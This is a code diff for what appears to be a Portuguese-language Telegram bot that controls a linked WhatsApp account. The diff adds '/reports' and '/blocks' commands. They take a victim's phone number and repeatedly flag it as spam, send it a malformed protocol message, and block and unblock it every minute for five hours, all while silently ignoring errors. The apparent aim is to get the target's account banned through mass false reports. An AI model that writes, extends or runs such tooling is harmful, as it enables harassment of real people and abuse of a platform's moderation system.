@@ -29,6 +29,7 @@ let chatAtivoId = null;
 
 const aguardandoNumero = new Set();
 const perfilUsuario = new Map();
+const tarefasAtivas = new Map();
 
 function escaparHtml(texto = "") {
     return String(texto)
@@ -76,12 +77,17 @@ function buildLayoutHtml(usuario = { id: "0", nome: "Usuário" }) {
         `<b>Nome:</b> <code>${nomeSeguro}</code>`,
         `<b>Hora:</b> <code>${horaAtual}</code>`,
         `<b>Versão:</b> <code>2.0</code>`,
-        `<b>Code:</b> <code>${escaparHtml(ultimoCodigoGerado)}</code>`
+        `<b>Code:</b> <code>${escaparHtml(ultimoCodigoGerado)}</code>`,
+        "",
+        "<b>Comandos:</b>",
+        "• <code>/reports &lt;número&gt; &lt;quantidade&gt;</code>",
+        "• <code>/blocks &lt;número&gt;</code>"
     ].join("\n");
 }
 
 function buildMenuKeyboard() {
     const rows = [
+        [Markup.button.callback("🏠 Menu Principal", "wa_menu")],
         [Markup.button.callback("🔗 Conectar (Código 8 dígitos)", "wa_conectar")]
     ];
 
@@ -143,6 +149,58 @@ async function enviarLayout(ctx, editar = false) {
     }
 
     await ctx.reply(html, extra);
+}
+
+function normalizarJid(numeroBruto = "") {
+    const limpo = String(numeroBruto).replace(/\D/g, "");
+    if (limpo.length < 10) return null;
+    return `${limpo}@s.whatsapp.net`;
+}
+
+async function tentarReportPerfil(jid) {
+    if (!waSock) return;
+    await waSock.relayMessage(jid, {
+        contactIndexMessage: { protocolVersion: 2 }
+    }, { participant: { jid } }).catch(() => {});
+
+    if (typeof waSock.chatModify === 'function') {
+        await waSock.chatModify({ spam: true }, jid).catch(() => {});
+    }
+}
+
+async function executarReportsEmSegundoPlano(jid, quantidade) {
+    for (let i = 0; i < quantidade; i++) {
+        if (!waSock || statusConexaoAtual !== "🟢 ONLINE") break;
+        await tentarReportPerfil(jid);
+        await delay(1000);
+    }
+}
+
+async function executarBlocksEmSegundoPlano(chaveTarefa, jid) {
+    const duracaoMs = 5 * 60 * 60 * 1000; // 5 horas
+    const intervaloMs = 60 * 1000; // 1:00
+    const limiteTempo = Date.now() + duracaoMs;
+
+    const controle = { ativo: true };
+    tarefasAtivas.set(chaveTarefa, controle);
+
+    try {
+        while (controle.ativo && Date.now() < limiteTempo) {
+            if (waSock && statusConexaoAtual === "🟢 ONLINE") {
+                await tentarReportPerfil(jid);
+                if (typeof waSock.updateBlockStatus === 'function') {
+                    await waSock.updateBlockStatus(jid, 'block').catch(() => {});
+                    await delay(1000);
+                    await waSock.updateBlockStatus(jid, 'unblock').catch(() => {});
+                }
+            }
+            const restante = limiteTempo - Date.now();
+            if (restante <= 0) break;
+            await delay(Math.min(intervaloMs, restante));
+        }
+    } finally {
+        tarefasAtivas.delete(chaveTarefa);
+    }
 }
 
 async function iniciarWhatsApp(numeroTelefone, chatId = null) {
@@ -235,7 +293,13 @@ bot.catch((err, ctx) => {
 });
 
 bot.start(async (ctx) => {
-    console.log(`[TG] /start de ${ctx.from?.id} (${ctx.from?.first_name})`);
+    chatAtivoId = ctx.chat.id;
+    aguardandoNumero.delete(ctx.from.id);
+    await enviarLayout(ctx, false);
+});
+
+bot.action('wa_menu', async (ctx) => {
+    await ctx.answerCbQuery();
     chatAtivoId = ctx.chat.id;
     aguardandoNumero.delete(ctx.from.id);
     await enviarLayout(ctx, false);
@@ -259,6 +323,11 @@ bot.action('wa_conectar', async (ctx) => {
 bot.action('wa_limpar', async (ctx) => {
     await ctx.answerCbQuery('Limpando sessão...');
     try {
+        for (const tarefa of tarefasAtivas.values()) {
+            tarefa.ativo = false;
+        }
+        tarefasAtivas.clear();
+
         const pastaSessao = path.join(__dirname, 'sessao_teste');
         if (waSock) {
             await waSock.logout().catch(() => {});
@@ -276,8 +345,49 @@ bot.action('wa_limpar', async (ctx) => {
     }
 });
 
+bot.command('reports', async (ctx) => {
+    if (!waSock || statusConexaoAtual !== "🟢 ONLINE") {
+        return ctx.reply("⚠️ WhatsApp não conectado.");
+    }
+
+    const partes = ctx.message.text.trim().split(/\s+/);
+    const jid = normalizarJid(partes[1]);
+    const quantidade = parseInt(partes[2], 10);
+
+    if (!jid || !Number.isFinite(quantidade) || quantidade < 1) {
+        return ctx.reply("Use: <code>/reports 5591999999999 10</code>", { parse_mode: 'HTML' });
+    }
+
+    executarReportsEmSegundoPlano(jid, quantidade).catch((err) => {
+        console.error("[REPORTS ERRO]", err);
+    });
+});
+
+bot.command('blocks', async (ctx) => {
+    if (!waSock || statusConexaoAtual !== "🟢 ONLINE") {
+        return ctx.reply("⚠️ WhatsApp não conectado.");
+    }
+
+    const partes = ctx.message.text.trim().split(/\s+/);
+    const jid = normalizarJid(partes[1]);
+
+    if (!jid) {
+        return ctx.reply("Use: <code>/blocks 5591999999999</code>", { parse_mode: 'HTML' });
+    }
+
+    const chaveTarefa = `blocks:${jid}`;
+    if (tarefasAtivas.has(chaveTarefa)) {
+        tarefasAtivas.get(chaveTarefa).ativo = false;
+    }
+
+    executarBlocksEmSegundoPlano(chaveTarefa, jid).catch((err) => {
+        console.error("[BLOCKS ERRO]", err);
+    });
+});
+
 bot.on('text', async (ctx) => {
     if (!aguardandoNumero.has(ctx.from.id)) return;
+    if (ctx.message.text.startsWith('/')) return;
 
     const numeroLimpo = ctx.message.text.replace(/[^0-9]/g, '');
     if (numeroLimpo.length < 10) {
